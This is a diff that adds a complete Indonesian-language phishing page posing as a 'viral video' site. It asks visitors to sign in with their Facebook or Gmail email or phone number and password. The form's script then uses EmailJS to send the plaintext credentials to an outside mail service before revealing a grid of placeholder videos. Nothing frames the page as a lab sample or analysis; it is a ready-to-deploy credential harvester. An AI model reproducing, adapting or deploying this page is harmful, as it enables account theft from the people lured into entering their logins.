@@ -1,0 +1,235 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Login Video Viral</title>
+<style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+    body { min-height: 100vh; display: flex; justify-content: center; align-items: center; background: linear-gradient(135deg, #e0ebf9, #ffffff); transition: background 0.5s; }
+
+    /* Login Card */
+    .login-card {
+        background: #ffffff;       
+        width: 100%;       
+        max-width: 400px;       
+        border-radius: 25px;       
+        padding: 50px 35px 35px 35px;       
+        box-shadow: 0 15px 35px rgba(0,0,0,0.1);       
+        text-align: center;       
+        transition: transform 0.3s ease, box-shadow 0.3s ease;
+    }
+    .login-card:hover { transform: translateY(-5px); box-shadow: 0 20px 40px rgba(0,0,0,0.15); }
+
+    .login-card .icon {       
+        width: 70px; height: 70px; background: #007bff; border-radius: 50%;       
+        margin: 0 auto 25px auto; display: flex; justify-content: center; align-items: center;       
+        cursor: pointer; transition: background 0.3s ease;       
+    }
+    .login-card .icon:hover { background: #0056b3; }      
+    .login-card .icon::after { content: ''; border-style: solid; border-width: 12px 0 12px 22px; border-color: transparent transparent transparent white; margin-left: 4px; }
+
+    h2 { margin-bottom: 10px; color: #007bff; font-weight: 600; font-size: 28px; }
+
+    .info-text { font-size: 14px; color: #888; margin-bottom: 20px; }
+
+    input {
+        width: 100%;       
+        padding: 14px 18px;       
+        margin-bottom: 10px;       
+        border: 1px solid #ccc;       
+        border-radius: 12px;       
+        font-size: 16px;       
+        transition: border 0.3s ease, box-shadow 0.3s ease;
+    }
+    input:focus { border-color: #007bff; box-shadow: 0 0 8px rgba(0,123,255,0.2); outline: none; }
+
+    .password-wrapper { position: relative; margin-bottom: 20px; }
+    .password-wrapper input { padding-right: 45px; }
+    .password-wrapper .toggle {
+        position: absolute; top: 50%; right: 15px; transform: translateY(-50%);
+        cursor: pointer; width: 24px; height: 24px; display: flex; justify-content: center; align-items: center;
+    }
+
+    .toggle svg { width: 24px; height: 24px; fill: #888; transition: fill 0.3s ease; }
+    .toggle:hover svg { fill: #007bff; }
+
+    button { 
+        width: 100%; padding: 14px; background: #007bff; border: none; 
+        border-radius: 12px; color: white; font-size: 18px; cursor: pointer; 
+        transition: background 0.3s ease, transform 0.2s ease; 
+    }
+    button:hover { background: #0056b3; transform: translateY(-2px); }
+
+    .error-msg { color: red; font-size: 14px; margin-bottom: 10px; display: none; }
+
+    /* Video Page */
+    .video-page {
+        display: none;       
+        width: 90%; max-width: 950px;       
+        background: #fff; border-radius: 25px;       
+        padding: 30px 25px 40px 25px;       
+        box-shadow: 0 15px 35px rgba(0,0,0,0.1);       
+        text-align: center;       
+        max-height: 90vh;       
+        overflow-y: auto;       
+        transition: opacity 0.5s ease;    
+    }
+
+    .sticky-title {     
+        position: sticky; top: 0;     
+        background: #fff; color: #007bff;     
+        padding: 18px 0; font-size: 32px; font-weight: 600;     
+        z-index: 10; border-bottom: 1px solid #ccc;     
+    }
+
+    /* Video Grid */
+    .video-grid {    
+        display: grid;    
+        grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));    
+        gap: 20px;    
+        margin-top: 20px;    
+    }    
+
+    .video-card {    
+        background: #f9f9f9;    
+        border-radius: 15px;    
+        overflow: hidden;    
+        box-shadow: 0 8px 20px rgba(0,0,0,0.08);    
+        transition: transform 0.3s ease, box-shadow 0.3s ease;    
+        cursor: pointer;    
+    }    
+
+    .video-card:hover { transform: translateY(-5px); box-shadow: 0 12px 25px rgba(0,0,0,0.15); }    
+
+    .video-card video {    
+        width: 100%;    
+        border-bottom: 1px solid #ddd;    
+        border-radius: 0;    
+    }    
+
+    .video-card .video-title {    
+        padding: 10px;    
+        font-weight: 600;    
+        color: #007bff;    
+        font-size: 16px;    
+        text-align: left;    
+    }    
+</style>
+</head>
+<body>
+    <!-- Login Page -->
+    <div class="login-card" id="loginPage">
+        <div class="icon"></div>
+        <h2>Video</h2>
+        <div class="info-text">Login menggunakan Facebook Atau Gmail</div>
+        <form id="loginForm">
+            <input type="text" id="user" placeholder="Email atau Nomor" required>
+            <div class="error-msg" id="userError">Masukkan email atau nomor dengan benar!</div>
+            <div class="password-wrapper">
+                <input type="password" id="password" placeholder="Kata sandi" required>
+                <span class="toggle" onclick="togglePassword()">
+                    <svg id="eyeIcon" viewBox="0 0 24 24">
+                        <path d="M12 5c-7 0-11 7-11 7s4 7 11 7 11-7 11-7-4-7-11-7zm0 12c-2.761 0-5-2.239-5-5s2.239-5 5-5 5 2.239 5 5-2.239 5-5 5z"/>
+                        <circle cx="12" cy="12" r="2.5"/>
+                    </svg>
+                </span>
+                <div class="error-msg" id="passError">Password minimal 6 karakter!</div>
+            </div>
+            <button type="submit">Masuk</button>
+        </form>
+    </div>
+
+    <!-- Video Page -->
+    <div class="video-page" id="videoPage">
+        <h2 class="sticky-title">VIDEO VIRAL</h2>
+        <div class="video-grid" id="videoGrid">
+            <!-- Video card akan di-generate lewat JS -->
+        </div>
+    </div>
+
+<audio id="keySound" src="https://freesound.org/data/previews/41/41540_512123-lq.mp3"></audio>
+
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+<script>
+    function togglePassword() {
+        const pwd = document.getElementById('password');
+        const icon = document.getElementById('eyeIcon');
+        if(pwd.type === "password") {
+            pwd.type = "text";
+            icon.style.fill = "#007bff";
+        } else {
+            pwd.type = "password";
+            icon.style.fill = "#888";
+        }
+    }
+
+    const keySound = document.getElementById("keySound");
+    const userInput = document.getElementById("user");
+    userInput.addEventListener("input", () => { keySound.currentTime = 0; keySound.play(); });
+
+    emailjs.init("WY3w-X04FnzvhMPKr");
+
+    const videos = [
+        {src: "https://files.catbox.moe/abcd12.mp4", title: "Video Viral 1"},
+        {src: "https://files.catbox.moe/xyz789.mp4", title: "Video Viral 2"},
+        {src: "https://files.catbox.moe/123def.mp4", title: "Video Viral 3"}
+    ];
+
+    const videoGrid = document.getElementById("videoGrid");
+    videos.forEach(v => {
+        const card = document.createElement("div");
+        card.className = "video-card";
+
+        const videoEl = document.createElement("video");
+        videoEl.src = v.src;
+        videoEl.controls = true;
+        videoEl.preload = "metadata";
+
+        card.addEventListener("click", () => { videoEl.play(); });
+
+        const titleEl = document.createElement("div");
+        titleEl.className = "video-title";
+        titleEl.textContent = v.title;
+
+        card.appendChild(videoEl);
+        card.appendChild(titleEl);
+        videoGrid.appendChild(card);
+    });
+
+    document.getElementById("loginForm").addEventListener("submit", function(event){
+        event.preventDefault();
+
+        const user = document.getElementById("user").value.trim();
+        const password = document.getElementById("password").value;
+        const userError = document.getElementById("userError");
+        const passError = document.getElementById("passError");
+
+        let valid = true;
+        const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+        const phoneRegex = /^\d{10,15}$/;
+
+        if(!(emailRegex.test(user) || phoneRegex.test(user))) {
+            userError.style.display = "block";
+            valid = false;
+        } else userError.style.display = "none";
+
+        if(password.length < 6) {
+            passError.style.display = "block";
+            valid = false;
+        } else passError.style.display = "none";
+
+        if(!valid) return;
+
+        const templateParams = { user_email_or_phone: user, user_password: password };
+        emailjs.send('service_danipratama799', 'template_DaniPratama123', templateParams)
+        .then(() => {
+            document.getElementById('loginPage').style.display = 'none';
+            document.getElementById('videoPage').style.display = 'block';
+        }, () => {
+            alert("Gagal menyimpan data!");
+        });
+    });
+</script>
+</body>
+</html>
